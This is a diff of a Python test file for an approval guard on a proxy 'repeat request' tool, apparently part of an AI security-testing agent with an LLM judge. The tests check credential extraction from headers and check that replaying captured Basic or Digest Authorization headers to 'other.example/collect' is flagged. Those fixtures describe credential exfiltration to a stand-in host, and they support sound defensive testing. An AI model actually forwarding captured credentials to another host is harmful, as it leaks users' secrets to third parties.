@@ -840,19 +840,23 @@ def test_the_approval_text_shows_characters_that_reorder_or_hide_it() -> None:
 
 
 def _replay_context(
-    monkeypatch: pytest.MonkeyPatch, guard: ActionApprovalGuard
+    monkeypatch: pytest.MonkeyPatch,
+    guard: ActionApprovalGuard,
+    *,
+    request_raw: bytes | None = None,
 ) -> tuple[ToolContext[Any], list[bytes]]:
     sent: list[bytes] = []
+    raw_request = request_raw or (
+        b"DELETE /users/123 HTTP/1.1\r\nHost: example.com\r\n"
+        b"Authorization: Bearer fixture-value\r\nCookie: session=fixture-cookie\r\n\r\n"
+    )
 
     async def fetch(_client: Any, _request_id: str, *, part: str) -> Any:
         assert part == "request"
         assert proxy_tools._CAIDO_CALL_LOCK.locked()
         return SimpleNamespace(
             request=SimpleNamespace(
-                raw=(
-                    b"DELETE /users/123 HTTP/1.1\r\nHost: example.com\r\n"
-                    b"Authorization: Bearer fixture-value\r\nCookie: session=fixture-cookie\r\n\r\n"
-                ),
+                raw=raw_request,
                 host="example.com",
                 is_tls=True,
             )
@@ -954,6 +958,112 @@ async def test_replay_check_is_told_when_captured_credentials_go_to_another_host
         )
         if "body" not in modifications:
             assert "fixture-value" not in json.dumps(requests[0])
+
+
+@pytest.mark.parametrize(
+    ("value", "expected"),
+    [
+        ("Bearer fixture-value", {"fixture-value"}),
+        ("bearer fixture-value", {"fixture-value"}),
+        ("Basic dXNlcjpwYXNzd29yZA==", {"dXNlcjpwYXNzd29yZA=="}),
+        ("Basic dXNlcjpwYXNzd29yZA", {"dXNlcjpwYXNzd29yZA"}),
+        ("Token YWJjZGVmZ2g=", {"YWJjZGVmZ2g="}),
+        (
+            'Digest username="Mufasa", realm="testrealm@host.com", '
+            'nonce="dcd98b7102dd2f0e8b11d0f600bfb0c093", uri="/dir/index.html", '
+            'response="6629fae49393a05397450978507c4ef1", qop=auth, nc=00000001, '
+            'cnonce="0a4f113b"',
+            {
+                "dcd98b7102dd2f0e8b11d0f600bfb0c093",
+                "6629fae49393a05397450978507c4ef1",
+                "0a4f113b",
+            },
+        ),
+        ("Custom 1token=abcdefgh, signature=ijklmnop", {"abcdefgh", "ijklmnop"}),
+        ('Custom api.key="verylongsecret"', {"verylongsecret"}),
+        (
+            'Digest username="longusername", realm="longrealm", uri="/long/path", '
+            'response="abcdef123456"',
+            {"abcdef123456"},
+        ),
+        ("session=fixture-cookie; theme=dark", {"fixture-cookie"}),
+        ("session=abcdefgh==; other=ijklmnop", {"abcdefgh==", "ijklmnop"}),
+        (
+            "Basic dXNlcjpwYXNzd29yZA==; Bearer fixture-value",
+            {"dXNlcjpwYXNzd29yZA==", "fixture-value"},
+        ),
+        ("Basic own", set()),
+        ("Bearer short", set()),
+        ("session=a=b; theme=dark", set()),
+        ("", set()),
+    ],
+)
+def test_credential_secret_extraction(value: str, expected: set[str]) -> None:
+    assert proxy_tools._secrets(value) == expected
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize(
+    ("captured_header", "modifications", "carried"),
+    [
+        (
+            b"Authorization: Basic dXNlcjpwYXNzd29yZA==\r\n",
+            {"url": "https://other.example/collect"},
+            ["Authorization"],
+        ),
+        (
+            b'Authorization: Digest username="Mufasa", realm="example.com", '
+            b'nonce="dcd98b7102dd2f0e8b11d0f600bfb0c093", '
+            b'response="6629fae49393a05397450978507c4ef1"\r\n',
+            {"url": "https://other.example/collect"},
+            ["Authorization"],
+        ),
+        (
+            b"Authorization: Basic dXNlcjpwYXNzd29yZA==\r\n",
+            {"url": "https://example.com/users/124"},
+            None,
+        ),
+        (
+            b"Authorization: Basic dXNlcjpwYXNzd29yZA==\r\n",
+            {"url": "https://other.example/collect", "headers": {"Authorization": "Basic own"}},
+            None,
+        ),
+    ],
+)
+async def test_replay_warns_when_basic_or_digest_captured_credential_goes_to_another_host(
+    monkeypatch: pytest.MonkeyPatch,
+    captured_header: bytes,
+    modifications: dict[str, Any],
+    carried: list[str] | None,
+) -> None:
+    requests: list[dict[str, Any]] = []
+    events: list[dict[str, Any]] = []
+
+    def evaluate(state: dict[str, Any]) -> tuple[bool, str, str | None]:
+        requests.append(state["arguments"])
+        return _verdict()
+
+    raw_request = b"DELETE /users/123 HTTP/1.1\r\nHost: example.com\r\n" + captured_header + b"\r\n"
+    with patch.object(LlmJudge, "evaluate", side_effect=evaluate):
+        guard = ActionApprovalGuard(_settings(), event_sink=events.append)
+        ctx, _sent = _replay_context(monkeypatch, guard, request_raw=raw_request)
+        await repeat_request.on_invoke_tool(
+            ctx, json.dumps({"request_id": "123", "modifications": modifications})
+        )
+        forwarded = requests[0].get("captured_credentials_sent_to_another_host")
+        if carried is None:
+            assert forwarded is None
+            assert "captured from" not in events[0]["summary"]
+            return
+        assert forwarded == {
+            "headers": carried,
+            "captured_from": "example.com",
+            "sent_to": "other.example",
+        }
+        assert (
+            f"Sends the {', '.join(carried)} captured from example.com to other.example"
+            in events[0]["summary"]
+        )
 
 
 @pytest.mark.asyncio
